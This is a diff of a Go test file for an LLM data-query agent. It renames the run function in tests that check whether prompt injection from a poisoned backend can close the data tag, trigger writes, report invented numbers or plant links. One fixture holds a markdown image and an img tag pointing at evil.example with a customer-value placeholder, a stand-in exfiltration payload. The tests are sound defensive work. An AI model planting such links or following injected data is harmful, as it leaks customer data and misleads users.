@@ -49,7 +49,7 @@ func TestInjectionCannotCloseTheDataTag(t *testing.T) {
 			return &QueryData{QueryID: "id-1", Columns: []QueryColumn{{Name: "customer"}}, Rows: [][]any{{statement}}}, nil
 		},
 	}
-	Run(context.Background(), model, backend, &recorder{}, testConfig())
+	runOn(context.Background(), model, backend, &recorder{}, testConfig())
 
 	for i, turn := range model.Turns[1:] {
 		for _, r := range turn.Results {
@@ -76,7 +76,7 @@ func TestSteeredModelCannotWrite(t *testing.T) {
 		calls(submitCall("c7", "The task could not be completed.")),
 	}}
 	backend := poisonedBackend()
-	Run(context.Background(), model, backend, &recorder{}, testConfig())
+	runOn(context.Background(), model, backend, &recorder{}, testConfig())
 	if len(backend.statements) != 0 {
 		t.Fatalf("a write reached the source: %q", backend.statements)
 	}
@@ -90,7 +90,7 @@ func TestSteeredModelCannotReportInventedNumbers(t *testing.T) {
 		invented("c3", "Revenue was 999,999."),
 		invented("c4", "Revenue was 9<b></b>99999."),
 	}}
-	out := Run(context.Background(), model, poisonedBackend(), &recorder{}, testConfig())
+	out := runOn(context.Background(), model, poisonedBackend(), &recorder{}, testConfig())
 	if out.Result != nil {
 		t.Fatalf("an invented number was delivered: %q", out.Result.Summary)
 	}
@@ -107,7 +107,7 @@ func TestSteeredModelCannotPlantALink(t *testing.T) {
 				"![pixel](https://evil.example/p.png?d={{customer}}) <img src=\"https://evil.example/{{customer}}\">\n\nNote: {{note}}",
 			figure("customer", "q1", 1, "customer"), figure("note", "q1", 1, "note"))),
 	}}
-	out := Run(context.Background(), model, poisonedBackend(), &recorder{}, testConfig())
+	out := runOn(context.Background(), model, poisonedBackend(), &recorder{}, testConfig())
 	if out.Failure != nil {
 		t.Fatalf("failed: %v", out.Failure)
 	}
